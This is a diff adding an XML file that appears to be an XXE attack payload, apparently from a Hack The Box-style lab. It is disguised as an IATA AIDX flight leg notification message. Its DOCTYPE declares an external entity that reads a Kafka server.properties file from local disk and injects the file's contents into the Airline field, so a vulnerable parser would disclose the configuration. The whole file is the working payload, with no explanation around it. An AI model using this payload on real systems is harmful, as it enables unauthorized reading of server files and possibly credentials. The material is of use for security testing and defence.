@@ -1,0 +1,17 @@
+<?xml version="1.0"?>
+<!DOCTYPE IATA_AIDX_FlightLegNotifRQ [
+  <!ENTITY xxe SYSTEM "file:///opt/kafka_2.13-4.3.1/config/server.properties">
+]>
+<IATA_AIDX_FlightLegNotifRQ xmlns="http://www.iata.org/IATA/2007/00"
+    Version="21.3" EchoToken="xxe-stream">
+  <Originator Code="HTB-XXE" Type="1"/>
+  <FlightLeg>
+    <LegIdentifier>
+      <Airline>&xxe;</Airline>
+      <FlightNumber>990021</FlightNumber>
+      <DepartureAirport>JFK</DepartureAirport>
+      <ArrivalAirport>LAX</ArrivalAirport>
+      <OriginDate>2026-10-11</OriginDate>
+    </LegIdentifier>
+  </FlightLeg>
+</IATA_AIDX_FlightLegNotifRQ>
